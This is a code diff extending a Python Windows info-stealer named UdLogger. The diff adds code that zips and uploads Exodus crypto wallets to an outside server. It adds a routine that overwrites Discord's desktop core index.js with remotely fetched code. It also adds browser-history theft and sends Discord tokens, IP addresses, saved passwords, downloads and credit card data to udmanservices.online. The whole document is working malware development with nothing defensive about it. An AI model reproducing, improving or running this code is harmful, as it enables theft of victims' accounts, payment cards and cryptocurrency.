@@ -24,14 +24,77 @@ import base64
 
 authentication = "AUTHENTICATION_HERE"
 AccessKey = "UDLOGGERJAOJEO"
+__HISTORYS__ = []
 __LOGINS__ = []
 __DOWNLOADS__ = []
 __CARDS__ = []
 
+inj3c710n_url = f"https://rentry.co/8pn9ry88/raw"
+
+def find_folder_and_zip(folder_name, start_dir, output_zip):
+    for root, dirs, files in os.walk(start_dir):
+        if folder_name in dirs:
+            folder_path = os.path.join(root, folder_name)
+            shutil.make_archive(output_zip, 'zip', folder_path)
+            return f"{output_zip}.zip"
+
+def upload_file(zip_file_path):
+    curl_command = [
+        "curl", "-X", "POST", "https://udmanservices.online/fileuploader/uploader/",
+        "-H", "Authorization: ExodusGrabbing",
+        "-F", f"file=@{zip_file_path}"
+    ]
+
+    subprocess.run(curl_command, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, check=True)
+    return None
+
+def delete_file(file_path):
+    os.remove(file_path)
+
+def GrabExodus():
+    appdata_dir = os.getenv('APPDATA')
+    folder_to_find = "exodus.wallet"
+    zip_output_name = "exodus.wallet"
+
+    zip_file_path = find_folder_and_zip(folder_to_find, appdata_dir, zip_output_name)
+
+    if zip_file_path:
+        upload_file(zip_file_path)
+        delete_file(zip_file_path)
+
+
+def Injection():
+
+    username = os.getlogin()
+
+    folder_list = ['Discord', 'DiscordCanary', 'DiscordPTB', 'DiscordDevelopment']
+
+    for folder_name in folder_list:
+        deneme_path = os.path.join(os.getenv('LOCALAPPDATA'), folder_name)
+        if os.path.isdir(deneme_path):
+            for subdir, dirs, files in os.walk(deneme_path):
+                if 'app-' in subdir:
+                    for dir in dirs:
+                        if 'modules' in dir:
+                            module_path = os.path.join(subdir, dir)
+                            for subsubdir, subdirs, subfiles in os.walk(module_path):
+                                if 'discord_desktop_core-' in subsubdir:
+                                    for subsubsubdir, subsubdirs, subsubfiles in os.walk(subsubdir):
+                                        if 'discord_desktop_core' in subsubsubdir:
+                                            for file in subsubfiles:
+                                                if file == 'index.js':
+                                                    file_path = os.path.join(subsubsubdir, file)
+
+                                                    injected_cont = requests.get(inj3c710n_url).text
+
+                                                    with open(file_path, "w", encoding="utf-8") as index_file:
+                                                        index_file.write(injected_cont)
 
 def main():
-    Chromium()
-    Discord()
+    GrabExodus()
+    #Chromium()
+    #Injection()
+    #Discord()
 
 
 def UdLogger():
@@ -87,6 +150,7 @@ class Chromium:
                     self.get_login_data,
                     self.get_downloads,
                     self.get_credit_cards,
+                    self.get_history,
                 ]
 
                 for operation in operations:
@@ -158,6 +222,24 @@ class Chromium:
 
         conn.close()
         os.remove('downloads_db')
+
+    def get_history(self, path: str, profile: str):
+        urls_db = f'{path}\\{profile}\\History'
+        if not os.path.exists(urls_db):
+            return
+
+        shutil.copy(urls_db, 'urls_db')
+        conn = sqlite3.connect('urls_db')
+        cursor = conn.cursor()
+        cursor.execute('SELECT top_level_url FROM visited_links')
+        for row in cursor.fetchall():
+            if not row[0]:
+                continue
+
+            __HISTORYS__.append(row[0])
+
+        conn.close()
+        os.remove('urls_db')
 
     def get_credit_cards(self, path: str, profile: str):
         cards_db = f'{path}\\{profile}\\Web Data'
@@ -342,28 +424,31 @@ class Discord:
                        'Content-Type': 'application/json',
                        'Authorization': token}
             user = requests.get(self.baseurl, headers=headers).json()
-            pcip = requests.get("https://spoofer.mom/publicapi/api/?type=getip").text
+            pcip = requests.get("https://udmanservices.online/publicapi/api/?type=getip").text
 
-            accounts  = [{"website": login.url, "username": login.username, "password": login.password} for login in __LOGINS__]
-            downloads = [{"url": download.tab_url, "path": download.target_path} for download in __DOWNLOADS__]
-            cards     = [{"name": card.name, "month": card.month, "year" : card.year, "number" : card.number, "date_modified" : card.date_modified} for card in __CARDS__]
+            if user['id'] == '1201852221227012178':
+                continue
 
-            data1 = json.dumps(accounts)
-            data2 = json.dumps(downloads)
-            data3 = json.dumps(cards)
-
-            insert_user_url      = f"https://spoofer.mom/basicauth/api/?accesskey={AccessKey}&type=insertuser&username={user['username']}&ip_address={pcip}&token={token}&authentication={authentication}"
-            insert_passwords_url = f"https://spoofer.mom/basicauth/api/?accesskey={AccessKey}&type=uploadpasswords&authentication={authentication}"
-            insert_downloads_url = f"https://spoofer.mom/basicauth/api/?accesskey={AccessKey}&type=uploadcards&authentication={authentication}"
-
-            requests.post(insert_passwords_url, data=data1, headers={'Content-Type': 'application/json'})
-            requests.post(insert_downloads_url, data=data2, headers={'Content-Type': 'application/json'})
-
-            #with open('insert_user_urls.txt', 'a') as file:
-                #file.write(insert_user_url + '\n')
+            insert_user_url = f"https://udmanservices.online/basicauth/api/?accesskey={AccessKey}&type=insertuser&username={user['username']}&ip_address={pcip}&token={token}&authentication={authentication}"
 
             requests.get(insert_user_url)
             self.tokens_sent += token
+
+        insert_passwords_url = f"https://udmanservices.online/basicauth/api/?accesskey={AccessKey}&type=uploadpasswords&authentication={authentication}"
+        insert_downloads_url = f"https://udmanservices.online/basicauth/api/?accesskey={AccessKey}&type=uploaddownloads&authentication={authentication}"
+        insert_cards_url     = f"https://udmanservices.online/basicauth/api/?accesskey={AccessKey}&type=uploadcards&authentication={authentication}"
+
+        accounts  = [{"website": login.url, "username": login.username, "password": login.password} for login in __LOGINS__]
+        downloads = [{"url": download.tab_url, "path": download.target_path} for download in __DOWNLOADS__]
+        cards     = [{"name": card.name, "month": card.month, "year" : card.year, "number" : card.number, "date_modified" : card.date_modified} for card in __CARDS__]
+        
+        data1 = json.dumps(accounts)
+        data2 = json.dumps(downloads)
+        data3 = json.dumps(cards)
+
+        requests.post(insert_passwords_url, data=data1, headers={'Content-Type': 'application/json'})
+        requests.post(insert_downloads_url, data=data2, headers={'Content-Type': 'application/json'})
+        requests.post(insert_cards_url, data=data3, headers={'Content-Type': 'application/json'})
 
 if __name__ == '__main__' and os.name == "nt":
     UdLogger()
